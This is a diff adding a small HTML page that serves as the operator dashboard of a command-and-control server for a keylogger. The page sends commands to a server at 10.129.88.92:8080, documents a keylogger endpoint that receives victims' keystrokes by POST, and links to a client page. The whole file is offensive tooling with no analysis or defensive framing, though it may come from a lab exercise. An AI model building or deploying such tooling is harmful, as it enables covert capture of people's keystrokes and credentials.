@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html><head><title>C2 DASHBOARD</title>
+<style>body{background:black;color:lime;font-family:monospace;padding:20px;}
+input{width:100%;padding:15px;background:#111;color:lime;border:1px solid lime;}
+.btn{padding:15px 30px;background:lime;color:black;border:none;cursor:pointer;}
+pre{background:#000;border:2px solid lime;padding:20px;height:400px;overflow:auto;}
+.msg{padding:15px;margin:10px 0;background:gold;color:black;}</style>
+</head><body>
+<h1>🔥 C2 SERVER LIVE - 10.129.88.92:8080</h1>
+<form method=post action="http://10.129.88.92:8080">
+<input name=cmd placeholder="start / end / stop" autofocus>
+<input type=submit value="EXECUTE →" class=btn>
+</form>
+<div class=msg id="status">LIVE LOGS BELOW ↓</div>
+<h2>📡 KEYLOGGER ENDPOINT:</h2>
+<pre>POST http://10.129.88.92:8080/keys
+data: keys=keystrokes</pre>
+<p><a href="http://10.129.88.92:8080" style="color:lime;">→ LIVE DASHBOARD</a> | 
+<a href="http://10.129.88.92:8080/static/c2_client.html" style="color:lime;">→ CLIENT PAGE</a></p>
+</body></html>
